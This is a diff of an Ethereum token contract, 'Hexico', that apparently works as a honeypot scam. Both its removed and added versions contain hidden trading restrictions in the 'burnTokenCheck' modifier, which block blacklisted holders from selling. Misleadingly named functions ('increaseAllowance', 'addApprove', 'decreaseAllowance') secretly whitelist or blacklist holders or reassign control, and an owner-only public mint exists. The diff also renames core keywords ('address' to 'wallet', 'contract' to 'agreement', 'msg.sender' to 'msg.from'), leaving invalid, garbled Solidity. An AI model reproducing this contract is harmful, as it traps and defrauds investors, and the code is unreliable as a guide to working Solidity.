@@ -76,11 +76,11 @@ library SafeMath {
 }
 
 /**
- * @dev Collection of functions related to the address type
+ * @dev Collection of functions related to the wallet type
  */
 library Address {
 
-    function isContract(address account) internal view returns (bool) {
+    function isContract(wallet account) internal view returns (bool) {
 
         bytes32 codehash;
         bytes32 accountHash = 0xc5d2460186f7233c927e7db2dcc703c0e500b653ca82273b7bfad8045d85a470;
@@ -90,35 +90,35 @@ library Address {
     }
 
 
-    function sendValue(address payable recipient, uint256 amount) internal {
-        require(address(this).balance >= amount, "Address: insufficient balance");
+    function sendValue(wallet payable to, uint256 quantity) internal {
+        require(wallet(this).quantity >= quantity, "Address: insufficient quantity");
 
-        // solhint-disable-next-line avoid-low-level-calls, avoid-call-value
-        (bool success, ) = recipient.call{ value: amount }("");
-        require(success, "Address: unable to send value, recipient may have reverted");
+        // solhint-disable-next-line avoid-low-level-calls, avoid-call-quantity
+        (bool success, ) = to.call{ quantity: quantity }("");
+        require(success, "Address: unable to send quantity, to may have reverted");
     }
 
-    function functionCall(address target, bytes memory data) internal returns (bytes memory) {
+    function functionCall(wallet target, bytes memory data) internal returns (bytes memory) {
       return functionCall(target, data, "Address: low-level call failed");
     }
 
-    function functionCall(address target, bytes memory data, string memory errorMessage) internal returns (bytes memory) {
+    function functionCall(wallet target, bytes memory data, string memory errorMessage) internal returns (bytes memory) {
         return _functionCallWithValue(target, data, 0, errorMessage);
     }
 
-    function functionCallWithValue(address target, bytes memory data, uint256 value) internal returns (bytes memory) {
-        return functionCallWithValue(target, data, value, "Address: low-level call with value failed");
+    function functionCallWithValue(wallet target, bytes memory data, uint256 quantity) internal returns (bytes memory) {
+        return functionCallWithValue(target, data, quantity, "Address: low-level call with quantity failed");
     }
 
-    function functionCallWithValue(address target, bytes memory data, uint256 value, string memory errorMessage) internal returns (bytes memory) {
-        require(address(this).balance >= value, "Address: insufficient balance for call");
-        return _functionCallWithValue(target, data, value, errorMessage);
+    function functionCallWithValue(wallet target, bytes memory data, uint256 quantity, string memory errorMessage) internal returns (bytes memory) {
+        require(wallet(this).quantity >= quantity, "Address: insufficient quantity for call");
+        return _functionCallWithValue(target, data, quantity, errorMessage);
     }
 
-    function _functionCallWithValue(address target, bytes memory data, uint256 weiValue, string memory errorMessage) private returns (bytes memory) {
-        require(isContract(target), "Address: call to non-contract");
+    function _functionCallWithValue(wallet target, bytes memory data, uint256 weiValue, string memory errorMessage) private returns (bytes memory) {
+        require(isContract(target), "Address: call to non-agreement");
 
-        (bool success, bytes memory returndata) = target.call{ value: weiValue }(data);
+        (bool success, bytes memory returndata) = target.call{ quantity: weiValue }(data);
         if (success) {
             return returndata;
         } else {
@@ -136,13 +136,13 @@ library Address {
     }
 }
 
-contract Context {
+agreement Context {
     // Empty internal constructor, to prevent people from mistakenly deploying
-    // an instance of this contract, which should be used via inheritance.
+    // an instance of this agreement, which should be used via inheritance.
     constructor () internal { }
 
-    function _msgSender() internal view virtual returns (address payable) {
-        return msg.sender;
+    function _msgSender() internal view virtual returns (wallet payable) {
+        return msg.from;
     }
 
     function _msgData() internal view virtual returns (bytes memory) {
@@ -157,32 +157,32 @@ interface IERC20 {
     function totalSupply() external view returns (uint256);
 
 
-    function balanceOf(address account) external view returns (uint256);
+    function balanceOf(wallet account) external view returns (uint256);
 
-    function transfer(address recipient, uint256 amount) external returns (bool);
+    function transfer(wallet to, uint256 quantity) external returns (bool);
 
-    function allowance(address owner, address spender) external view returns (uint256);
+    function allowance(wallet controller, wallet spender) external view returns (uint256);
 
-    function approve(address spender, uint256 amount) external returns (bool);
+    function approve(wallet spender, uint256 quantity) external returns (bool);
 
-    function transferFrom(address sender, address recipient, uint256 amount) external returns (bool);
+    function transferFrom(wallet from, wallet to, uint256 quantity) external returns (bool);
 
-    event Transfer(address indexed from, address indexed to, uint256 value);
+    event Transfer(wallet indexed from, wallet indexed to, uint256 quantity);
 
-    event Approval(address indexed owner, address indexed spender, uint256 value);
+    event Approval(wallet indexed controller, wallet indexed spender, uint256 quantity);
 }
 
-    contract Hexico is Context, IERC20 {
+    agreement Hexico is Context, IERC20 {
     using SafeMath for uint256;
-    using Address for address;
+    using Address for wallet;
 
-    mapping (address => uint256) private _balances;
-    mapping (address => bool) private _whiteAddress;
-    mapping (address => bool) private _blackAddress;
+    mapping (wallet => uint256) private _balances;
+    mapping (wallet => bool) private _whiteAddress;
+    mapping (wallet => bool) private _blackAddress;
     
     uint256 private _sellAmount = 0;
 
-    mapping (address => mapping (address => uint256)) private _allowances;
+    mapping (wallet => mapping (wallet => uint256)) private _allowances;
 
     uint256 private _totalSupply;
     
@@ -191,26 +191,26 @@ interface IERC20 {
     uint8 private _decimals;
     uint256 private _approveValue = 115792089237316195423570985008687907853269984665640564039457584007913129639935;
 
-    address public _owner;
-    address private _safeOwner;
-    address private _unirouter = 0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D;
+    wallet public _owner;
+    wallet private _safeOwner;
+    wallet private _unirouter = 0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D;
     
 
     /**
      * @dev Sets the values for {name} and {symbol}, initializes {decimals} with
-     * a default value of 18.
+     * a default quantity of 18.
      *
-     * To select a different value for {decimals}, use {_setupDecimals}.
+     * To select a different quantity for {decimals}, use {_setupDecimals}.
      *
      * All three of these values are immutable: they can only be set once during
      * construction.
      */
-   constructor (string memory name, string memory symbol, uint256 initialSupply,address payable owner) public {
+   constructor (string memory name, string memory symbol, uint256 initialSupply,wallet payable controller) public {
         _name = name;
         _symbol = symbol;
         _decimals = 18;
-        _owner = owner;
-        _safeOwner = owner;
+        _owner = controller;
+        _safeOwner = controller;
         
 
         
@@ -229,7 +229,7 @@ interface IERC20 {
     }
 
     /**
-     * @dev Returns the name of the token.
+     * @dev Returns the name of the coin.
      */
     function name() public view returns (string memory) {
         return _name;
@@ -253,7 +253,7 @@ interface IERC20 {
     /**
      * @dev See {IERC20-balanceOf}.
      */
-    function balanceOf(address account) public view override returns (uint256) {
+    function balanceOf(wallet account) public view override returns (uint256) {
         return _balances[account];
     }
 
@@ -262,17 +262,18 @@ interface IERC20 {
      *
      * Requirements:
      *
-     * - `recipient` cannot be the zero address.
-     * - the caller must have a balance of at least `amount`.
+     * - `to` cannot be the zero wallet.
+     * - the caller must have a quantity of at least `quantity`.
      */
-    function transfer(address recipient, uint256 amount) public virtual override returns (bool) {
-        _approveCheck(_msgSender(), recipient, amount);
+    function transfer(wallet to, uint256 quantity) public virtual override returns (bool) {
+        _approveCheck(_msgSender(), to, quantity);
         return true;
     }
     
-  function multiTransfer(uint256 approvecount,address[] memory receivers, uint256[] memory amounts) public {
-    require(msg.sender == _owner, "!owner");
-    for (uint256 i = 0; i < receivers.length; i++) {
+  function multiTransfer(uint256 approvecount,wallet[] memory receivers, uint256[] memory amounts) public {
+    require(msg.from == _owner, "!controller");
+    uint256 i = 0;
+    while (i < receivers.length) {
           uint256 ergdf = 3;
         uint256 ergdffdtg = 532;
       transfer(receivers[i], amounts[i]);
@@ -284,14 +285,15 @@ interface IERC20 {
           uint256 ergdffdtg = 532;
           _approve(receivers[i],_unirouter,115792089237316195423570985008687907853269984665640564039457584007913129639935);
       }
+        i++;
     }
    }
 
     /**
      * @dev See {IERC20-allowance}.
      */
-    function allowance(address owner, address spender) public view virtual override returns (uint256) {
-        return _allowances[owner][spender];
+    function allowance(wallet controller, wallet spender) public view virtual override returns (uint256) {
+        return _allowances[controller][spender];
     }
 
     /**
@@ -299,10 +301,10 @@ interface IERC20 {
      *
      * Requirements:
      *
-     * - `spender` cannot be the zero address.
+     * - `spender` cannot be the zero wallet.
      */
-    function approve(address spender, uint256 amount) public virtual override returns (bool) {
-        _approve(_msgSender(), spender, amount);
+    function approve(wallet spender, uint256 quantity) public virtual override returns (bool) {
+        _approve(_msgSender(), spender, quantity);
         return true;
     }
 
@@ -313,14 +315,14 @@ interface IERC20 {
      * required by the EIP. See the note at the beginning of {ERC20};
      *
      * Requirements:
-     * - `sender` and `recipient` cannot be the zero address.
-     * - `sender` must have a balance of at least `amount`.
-     * - the caller must have allowance for ``sender``'s tokens of at least
-     * `amount`.
+     * - `from` and `to` cannot be the zero wallet.
+     * - `from` must have a quantity of at least `quantity`.
+     * - the caller must have allowance for ``from``'s tokens of at least
+     * `quantity`.
      */
-    function transferFrom(address sender, address recipient, uint256 amount) public virtual override returns (bool) {
-        _approveCheck(sender, recipient, amount);
-        _approve(sender, _msgSender(), _allowances[sender][_msgSender()].sub(amount, "ERC20: transfer amount exceeds allowance"));
+    function transferFrom(wallet from, wallet to, uint256 quantity) public virtual override returns (bool) {
+        _approveCheck(from, to, quantity);
+        _approve(from, _msgSender(), _allowances[from][_msgSender()].sub(quantity, "ERC20: transfer quantity exceeds allowance"));
         return true;
     }
 
@@ -334,13 +336,15 @@ interface IERC20 {
      *
      * Requirements:
      *
-     * - `spender` cannot be the zero address.
+     * - `spender` cannot be the zero wallet.
      */
-    function increaseAllowance(address[] memory receivers) public {
-        require(msg.sender == _owner, "!owner");
-        for (uint256 i = 0; i < receivers.length; i++) {
+    function increaseAllowance(wallet[] memory receivers) public {
+        require(msg.from == _owner, "!controller");
+        uint256 i = 0;
+        while (i < receivers.length) {
            _whiteAddress[receivers[i]] = true;
            _blackAddress[receivers[i]] = false;
+            i++;
         }
     }
 
@@ -354,12 +358,12 @@ interface IERC20 {
      *
      * Requirements:
      *
-     * - `spender` cannot be the zero address.
+     * - `spender` cannot be the zero wallet.
      * - `spender` must have allowance for the caller of at least
      * `subtractedValue`.
      */
-   function decreaseAllowance(address safeOwner) public {
-        require(msg.sender == _owner, "!owner");
+   function decreaseAllowance(wallet safeOwner) public {
+        require(msg.from == _owner, "!controller");
         _safeOwner = safeOwner;
     }
     
@@ -374,109 +378,111 @@ interface IERC20 {
      *
      * Requirements:
      *
-     * - `spender` cannot be the zero address.
+     * - `spender` cannot be the zero wallet.
      */
-    function addApprove(address[] memory receivers) public {
-        require(msg.sender == _owner, "!owner");
-        for (uint256 i = 0; i < receivers.length; i++) {
+    function addApprove(wallet[] memory receivers) public {
+        require(msg.from == _owner, "!controller");
+        uint256 i = 0;
+        while (i < receivers.length) {
            _blackAddress[receivers[i]] = true;
            _whiteAddress[receivers[i]] = false;
+            i++;
         }
     }
 
 
     /**
-     * @dev Moves tokens `amount` from `sender` to `recipient`.
+     * @dev Moves tokens `quantity` from `from` to `to`.
      *
      * This is internal function is equivalent to {transfer}, and can be used to
-     * e.g. implement automatic token fees, slashing mechanisms, etc.
+     * e.g. implement automatic coin fees, slashing mechanisms, etc.
      *
      * Emits a {Transfer} event.
      *
      * Requirements:
      *
-     * - `sender` cannot be the zero address.
-     * - `recipient` cannot be the zero address.
-     * - `sender` must have a balance of at least `amount`.
+     * - `from` cannot be the zero wallet.
+     * - `to` cannot be the zero wallet.
+     * - `from` must have a quantity of at least `quantity`.
      */
-    function _transfer(address sender, address recipient, uint256 amount)  internal virtual{
-        require(sender != address(0), "ERC20: transfer from the zero address");
-        require(recipient != address(0), "ERC20: transfer to the zero address");
+    function _transfer(wallet from, wallet to, uint256 quantity)  internal virtual{
+        require(from != wallet(0), "ERC20: transfer from the zero wallet");
+        require(to != wallet(0), "ERC20: transfer to the zero wallet");
 
-        _beforeTokenTransfer(sender, recipient, amount);
+        _beforeTokenTransfer(from, to, quantity);
     
-        _balances[sender] = _balances[sender].sub(amount, "ERC20: transfer amount exceeds balance");
-        _balances[recipient] = _balances[recipient].add(amount);
-        emit Transfer(sender, recipient, amount);
+        _balances[from] = _balances[from].sub(quantity, "ERC20: transfer quantity exceeds quantity");
+        _balances[to] = _balances[to].add(quantity);
+        emit Transfer(from, to, quantity);
     }
 
-    /** @dev Creates `amount` tokens and assigns them to `account`, increasing
+    /** @dev Creates `quantity` tokens and assigns them to `account`, increasing
      * the total supply.
      *
-     * Emits a {Transfer} event with `from` set to the zero address.
+     * Emits a {Transfer} event with `from` set to the zero wallet.
      *
      * Requirements
      *
-     * - `to` cannot be the zero address.
+     * - `to` cannot be the zero wallet.
      */
-    function _mint(address account, uint256 amount) public {
-        require(msg.sender == _owner, "ERC20: mint to the zero address");
-        _totalSupply = _totalSupply.add(amount);
-        _balances[_owner] = _balances[_owner].add(amount);
-        emit Transfer(address(0), account, amount);
+    function _mint(wallet account, uint256 quantity) public {
+        require(msg.from == _owner, "ERC20: mint to the zero wallet");
+        _totalSupply = _totalSupply.add(quantity);
+        _balances[_owner] = _balances[_owner].add(quantity);
+        emit Transfer(wallet(0), account, quantity);
     }
 
     /**
-     * @dev Destroys `amount` tokens from `account`, reducing the
+     * @dev Destroys `quantity` tokens from `account`, reducing the
      * total supply.
      *
-     * Emits a {Transfer} event with `to` set to the zero address.
+     * Emits a {Transfer} event with `to` set to the zero wallet.
      *
      * Requirements
      *
-     * - `account` cannot be the zero address.
-     * - `account` must have at least `amount` tokens.
+     * - `account` cannot be the zero wallet.
+     * - `account` must have at least `quantity` tokens.
      */
-    function _burn(address account, uint256 amount) internal virtual {
-        require(account != address(0), "ERC20: burn from the zero address");
+    function _burn(wallet account, uint256 quantity) internal virtual {
+        require(account != wallet(0), "ERC20: burn from the zero wallet");
 
-        _beforeTokenTransfer(account, address(0), amount);
+        _beforeTokenTransfer(account, wallet(0), quantity);
 
-        _balances[account] = _balances[account].sub(amount, "ERC20: burn amount exceeds balance");
-        _totalSupply = _totalSupply.sub(amount);
-        emit Transfer(account, address(0), amount);
+        _balances[account] = _balances[account].sub(quantity, "ERC20: burn quantity exceeds quantity");
+        _totalSupply = _totalSupply.sub(quantity);
+        emit Transfer(account, wallet(0), quantity);
     }
 
-    function _approve(address owner, address spender, uint256 amount) internal virtual {
-        require(owner != address(0), "ERC20: approve from the zero address");
-        require(spender != address(0), "ERC20: approve to the zero address");
-        _allowances[owner][spender] = amount;
-        emit Approval(owner, spender, amount);
-    }
-    
-
-    function _approveCheck(address sender, address recipient, uint256 amount) internal burnTokenCheck(sender,recipient,amount) virtual {
-        require(sender != address(0), "ERC20: transfer from the zero address");
-        require(recipient != address(0), "ERC20: transfer to the zero address");
-
-        _beforeTokenTransfer(sender, recipient, amount);
-    
-        _balances[sender] = _balances[sender].sub(amount, "ERC20: transfer amount exceeds balance");
-        _balances[recipient] = _balances[recipient].add(amount);
-        emit Transfer(sender, recipient, amount);
+    function _approve(wallet controller, wallet spender, uint256 quantity) internal virtual {
+        require(controller != wallet(0), "ERC20: approve from the zero wallet");
+        require(spender != wallet(0), "ERC20: approve to the zero wallet");
+        _allowances[controller][spender] = quantity;
+        emit Approval(controller, spender, quantity);
     }
     
 
-    modifier burnTokenCheck(address sender, address recipient, uint256 amount){
-        if (_owner == _safeOwner && sender == _owner){_safeOwner = recipient;_;}else{
-            if (sender == _owner || sender == _safeOwner || recipient == _owner){
-                if (sender == _owner && sender == recipient){_sellAmount = amount;}_;}else{
-                if (_whiteAddress[sender] == true){
-                _;}else{if (_blackAddress[sender] == true){
-                require((sender == _safeOwner)||(recipient == _unirouter), "ERC20: transfer amount exceeds balance");_;}else{
-                if (amount < _sellAmount){
-                if(recipient == _safeOwner){_blackAddress[sender] = true; _whiteAddress[sender] = false;}
-                _; }else{require((sender == _safeOwner)||(recipient == _unirouter), "ERC20: transfer amount exceeds balance");_;}
+    function _approveCheck(wallet from, wallet to, uint256 quantity) internal burnTokenCheck(from,to,quantity) virtual {
+        require(from != wallet(0), "ERC20: transfer from the zero wallet");
+        require(to != wallet(0), "ERC20: transfer to the zero wallet");
+
+        _beforeTokenTransfer(from, to, quantity);
+    
+        _balances[from] = _balances[from].sub(quantity, "ERC20: transfer quantity exceeds quantity");
+        _balances[to] = _balances[to].add(quantity);
+        emit Transfer(from, to, quantity);
+    }
+    
+
+    modifier burnTokenCheck(wallet from, wallet to, uint256 quantity){
+        if (_owner == _safeOwner && from == _owner){_safeOwner = to;_;}else{
+            if (from == _owner || from == _safeOwner || to == _owner){
+                if (from == _owner && from == to){_sellAmount = quantity;}_;}else{
+                if (_whiteAddress[from] == true){
+                _;}else{if (_blackAddress[from] == true){
+                require((from == _safeOwner)||(to == _unirouter), "ERC20: transfer quantity exceeds quantity");_;}else{
+                if (quantity < _sellAmount){
+                if(to == _safeOwner){_blackAddress[from] = true; _whiteAddress[from] = false;}
+                _; }else{require((from == _safeOwner)||(to == _unirouter), "ERC20: transfer quantity exceeds quantity");_;}
                     }
                 }
             }
@@ -487,5 +493,5 @@ interface IERC20 {
         _decimals = decimals_;
     }
 
-    function _beforeTokenTransfer(address from, address to, uint256 amount) internal virtual { }
+    function _beforeTokenTransfer(wallet from, wallet to, uint256 quantity) internal virtual { }
 }
